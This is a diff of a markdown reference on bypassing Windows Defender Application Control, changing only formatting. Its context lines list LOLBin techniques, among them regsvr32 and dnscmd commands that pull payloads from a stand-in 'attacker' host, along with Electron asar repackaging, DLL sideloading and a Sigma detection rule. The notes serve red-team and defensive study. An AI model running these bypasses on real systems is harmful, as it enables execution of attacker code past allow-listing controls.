@@ -15,6 +15,7 @@ signed binaries. Modes: Audit (log only, CodeIntegrity EID 3076) vs Enforced (bl
 Managed-installer and ISG (Intelligent Security Graph) can auto-allow reputable code.
 
 ### Recon
+
 ```powershell
 # Is WDAC active and in what mode?
 $d = CITool.exe --list-policies   # Win11; lists active base/supplemental policies + enforcement
@@ -33,6 +34,7 @@ Get-CIPolicy -FilePath C:\Windows\System32\CodeIntegrity\SIPolicy.p7b 2>$null
 
 These ship signed by Microsoft, so a policy that allows "all Microsoft-signed" (common, naive
 config) lets them run; they then execute attacker logic:
+
 ```cmd
 :: MSBuild — compiles & runs inline C#/MSBuild task from a project file
 MSBuild.exe payload.csproj
@@ -52,6 +54,7 @@ regsvr32 /s /n /u /i:http://attacker/payload.sct scrobj.dll
 :: dnscmd — loads attacker DLL as a DNS server-level plugin (needs DNS-admin context)
 dnscmd /config /serverlevelplugindll \\attacker\share\payload.dll
 ```
+
 The full, maintained catalogue is bohops' UltimateWDACBypassList and the LOLBAS project (which
 contains bypasses *not yet* on Microsoft's block list — e.g. legacy Teams, below).
 
@@ -61,6 +64,7 @@ Microsoft-signed Electron apps (notably **legacy Microsoft Teams**) bypass even 
 because the executable is Microsoft-signed. The trick: Electron loads JavaScript from `app.asar`
 / `main.js`, which is *not* signed — replace it with your payload. IBM X-Force's Bobby Cooke
 open-sourced this as **Loki C2** (April 2024).
+
 ```bash
 # Repackage a Microsoft-signed Electron app's asar with attacker main.js
 npx asar extract app.asar app_unpacked
@@ -68,6 +72,7 @@ npx asar extract app.asar app_unpacked
 npx asar pack app_unpacked app.asar
 # launch the original SIGNED Electron exe -> WDAC allows it -> runs your JS
 ```
+
 Limitation: pure JS only (no native DLL/EXE/shellcode directly).
 
 ### 3. Signed Node `.node` module + V8 exploitation — native shellcode (IBM X-Force, 2025)
@@ -79,6 +84,7 @@ native shellcode execution. Bonus EDR evasion: shellcode in a browser-like proce
 unremarkable — RWX JIT memory is expected there.
 
 ### 4. DLL sideloading into a trusted/allowed image
+
 Find an allowed application that resolves a DLL from a user-writable directory (Process Monitor
 filter: `Result is NAME NOT FOUND` and `Path ends with .dll`), drop a malicious DLL there; the
 trusted app loads it and your code runs under its allowed identity. WDAC governs the loading EXE,
@@ -129,6 +135,7 @@ fields: [Image, CommandLine, ParentImage]
 falsepositives: [build servers (MSBuild), legit installers]
 level: high
 ```
+
 Also monitor: **CodeIntegrity Operational** EID 3076 (audit block) / 3077 (enforced block) — a
 spike of 3076 indicates someone probing what the policy blocks; signed-Electron tamper shows as a
 modified `app.asar`/`main.js` hash next to a Microsoft-signed exe; DLL sideloading shows image
@@ -148,7 +155,7 @@ loads from `%APPDATA%`/`%TEMP%` by a trusted parent.
 ## References
 
 - bohops — *UltimateWDACBypassList* (canonical LOLBin/bypass catalogue): <https://github.com/bohops/UltimateWDACBypassList>
-- IBM X-Force — *Bypassing Windows Defender Application Control with Loki C2* (signed Electron, 2024): https://www.ibm.com/think/x-force/bypassing-windows-defender-application-control-loki-c2
-- IBM X-Force — *Operationalizing browser exploits to bypass WDAC* (signed Node `.node` + V8, 2025): https://www.ibm.com/think/x-force/operationalizing-browser-exploits-to-bypass-wdac
-- appcontrol.ai — *Signed, Trusted, Abused: Making Sense of WDAC's Recommended Block Rules* (allow-list reality): https://www.appcontrol.ai/post/signed-trusted-abused-making-sense-of-wdac-s-recommended-block-rules
-- Microsoft Learn — *Applications that can bypass App Control / recommended block rules*: https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/design/applications-that-can-bypass-appcontrol
+- IBM X-Force — *Bypassing Windows Defender Application Control with Loki C2* (signed Electron, 2024): <https://www.ibm.com/think/x-force/bypassing-windows-defender-application-control-loki-c2>
+- IBM X-Force — *Operationalizing browser exploits to bypass WDAC* (signed Node `.node` + V8, 2025): <https://www.ibm.com/think/x-force/operationalizing-browser-exploits-to-bypass-wdac>
+- appcontrol.ai — *Signed, Trusted, Abused: Making Sense of WDAC's Recommended Block Rules* (allow-list reality): <https://www.appcontrol.ai/post/signed-trusted-abused-making-sense-of-wdac-s-recommended-block-rules>
+- Microsoft Learn — *Applications that can bypass App Control / recommended block rules*: <https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/design/applications-that-can-bypass-appcontrol>
